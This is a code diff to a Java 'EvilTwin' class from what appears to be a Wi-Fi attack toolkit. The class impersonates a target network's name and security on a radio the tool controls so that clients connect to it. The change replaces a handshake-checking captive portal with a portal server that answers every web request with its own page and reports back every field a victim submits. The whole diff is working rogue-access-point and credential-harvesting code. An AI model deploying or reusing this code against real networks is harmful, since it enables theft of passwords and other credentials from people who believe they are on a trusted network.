@@ -3,14 +3,13 @@ package opx.wifi.engine.attacks;
 import opx.wifi.engine.AccessPoint;
 import opx.wifi.engine.ScanBook;
 import opx.wifi.engine.chips.WifiChip;
+import opx.wifi.engine.dot11.Frame;
 import opx.wifi.engine.dot11.Ie;
 import opx.wifi.engine.dot11.Mac;
-import opx.wifi.engine.dot11.Frame;
-import opx.wifi.engine.portal.UserspaceAp;
+import opx.wifi.engine.portal.PortalServer;
 
 import org.json.JSONObject;
 
-import java.io.IOException;
 import java.util.ArrayList;
 import java.util.LinkedHashSet;
 import java.util.List;
@@ -20,30 +19,26 @@ import java.util.Set;
 
 /**
  * A twin of the target's network: the same name and security on a radio we control, so a client
- * that comes looking associates with us. With the portal on, we host an open AP with our own
- * DHCP, DNS and HTTP page, and every password a client types is checked against the captured
- * handshake.
+ * that comes looking associates with us. With the portal on, every HTTP request is answered by
+ * our own page and the fields a client submits are reported back.
  */
 public final class EvilTwin extends Campaign {
 
     private final ScanBook book;
     private final boolean portal;
+    private final int portalPort;
     private final long beaconGap;
     private final Set<String> probing = new LinkedHashSet<>();
-    private volatile UserspaceAp.Verifier verifier;
-    private volatile UserspaceAp ap;
+    private volatile PortalServer server;
+    private volatile Events sink;
 
     public EvilTwin(WifiChip chip, String bssid, JSONObject options, ScanBook book,
                     boolean portal) {
         super(chip, bssid, options);
         this.book = book;
         this.portal = portal;
+        this.portalPort = options.optInt("portal_port", 8080);
         this.beaconGap = Math.max(20, options.optLong("beacon_gap", 100));
-    }
-
-    /** The vault check a password submitted on the portal is run against. */
-    public void setVerifier(UserspaceAp.Verifier verifier) {
-        this.verifier = verifier;
     }
 
     @Override
@@ -59,14 +54,14 @@ public final class EvilTwin extends Campaign {
         }
     }
 
-    /** Every frame the radio hears, for the open portal AP when it is running. */
-    public void onFrame(byte[] mpdu) {
-        UserspaceAp running = ap;
-        if (running != null) running.onFrame(mpdu);
+    public int portalPort() {
+        PortalServer running = server;
+        return running == null ? portalPort : running.port();
     }
 
     @Override
     protected void run(Events events) throws Exception {
+        sink = events;
         AccessPoint target = book.get(bssid);
         String ssid = target == null || target.ssid.isEmpty() ? options.optString("ssid") : target.ssid;
         if (ssid == null || ssid.isEmpty()) {
@@ -78,18 +73,43 @@ public final class EvilTwin extends Campaign {
 
         byte[] twin = Mac.randomClient();
         twin[0] = (byte) ((twin[0] & 0xFC) | 0x02);          // locally administered, unicast
-        String twinText = Mac.text(twin);
-
-        if (portal) {
-            runPortal(events, ssid, channel, twin, twinText);
-            return;
-        }
-
         byte[] rsn = target == null ? Ie.GENERIC_RSN : Ie.forcePskAkm(target.rsnIe, false);
         boolean privacy = rsn != null;
         if (rsn == null) rsn = Ie.GENERIC_RSN;
 
+        String twinText = Mac.text(twin);
         log(events, "twin '" + ssid + "' on channel " + channel + " as " + twinText);
+
+        if (portal) {
+            PortalServer portalServer = new PortalServer(portalPort, ssid, new PortalServer.Listener() {
+                @Override
+                public void onReady(int port) {
+                    log(events, "portal listening on port " + port);
+                }
+
+                @Override
+                public void onSubmission(Map<String, String> fields) {
+                    JSONObject found = event("portal_credentials");
+                    try {
+                        found.put("bssid", bssid).put("twin", twinText).put("fields", new JSONObject(fields));
+                    } catch (Exception ignored) {
+                        // Strings and a map of strings only.
+                    }
+                    events.emit(found);
+                }
+
+                @Override
+                public void onClosed() {
+                    log(events, "portal closed");
+                }
+            });
+            try {
+                portalServer.start();
+                server = portalServer;
+            } catch (Exception e) {
+                log(events, "cannot open the portal on port " + portalPort + ": " + e.getMessage());
+            }
+        }
 
         int rounds = Math.max(1, options.optInt("rounds", 600));
         int csaChannel = options.optInt("csa_channel", 0);
@@ -121,91 +141,19 @@ public final class EvilTwin extends Campaign {
             }
             sleep(beaconGap);
         }
+
+        PortalServer running = server;
+        server = null;
+        if (running != null) running.stop();
+        sink = null;
         log(events, "twin stopped");
-    }
-
-    /**
-     * The open AP with the captive portal: DHCH, DNS and HTTP are answered in user space by
-     * {@link UserspaceAp}; the campaign only keeps the log and the submit check wired.
-     */
-    private void runPortal(Events events, String ssid, int channel, byte[] twin, String twinText) {
-        String templatePath = options.optString("template_path");
-        String successPath = options.optString("success_path");
-        String portalHtml = UserspaceAp.preparePortalHtml(UserspaceAp.readHtml(templatePath), ssid);
-        String successHtml = UserspaceAp.readHtml(successPath);
-
-        UserspaceAp.Radio radio = new UserspaceAp.Radio() {
-            @Override
-            public void transmit(byte[] frame) throws IOException {
-                chip.transmit(frame);
-            }
-
-            @Override
-            public byte[] mac() {
-                return twin;
-            }
-        };
-        UserspaceAp.Verifier check = verifier;
-        UserspaceAp.Verifier wrapped = password -> {
-            boolean ok = false;
-            if (check != null) {
-                try {
-                    ok = check.verify(password);
-                } catch (Exception ignored) {
-                    ok = false;
-                }
-            }
-            JSONObject found = event("portal_credentials");
-            try {
-                JSONObject fields = new JSONObject();
-                fields.put("password", password);
-                found.put("bssid", bssid).put("twin", twinText)
-                        .put("fields", fields).put("ok", ok);
-            } catch (Exception ignored) {
-                // Strings and a boolean only.
-            }
-            events.emit(found);
-            JSONObject verdict = event("psk_verified");
-            try {
-                verdict.put("ok", ok);
-            } catch (Exception ignored) {
-                // A plain boolean.
-            }
-            events.emit(verdict);
-            return ok;
-        };
-
-        UserspaceAp running = new UserspaceAp(radio, twin, ssid, channel, null,
-                portalHtml, successHtml, wrapped, line -> log(events, line));
-        ap = running;
-        log(events, "twin '" + ssid + "' on channel " + channel + " as " + twinText);
-        try {
-            running.start();
-            long nextReport = System.currentTimeMillis() + 20_000L;
-            while (!shouldStop() && running.isRunning()) {
-                sleep(1000);
-                if (!running.failReason().isEmpty()) {
-                    log(events, "AP failed: " + running.failReason());
-                    break;
-                }
-                if (System.currentTimeMillis() >= nextReport) {
-                    nextReport = System.currentTimeMillis() + 20_000L;
-                    progress(events, 50, "AP '" + ssid + "' on channel " + channel);
-                }
-            }
-            if (running.matched()) log(events, "portal password matched the handshake");
-        } finally {
-            ap = null;
-            running.stop();
-        }
-        log(events, "portal stopped");
     }
 
     @Override
     public void stop() {
         super.stop();
-        UserspaceAp running = ap;
-        ap = null;
+        PortalServer running = server;
+        server = null;
         if (running != null) running.stop();
     }
 
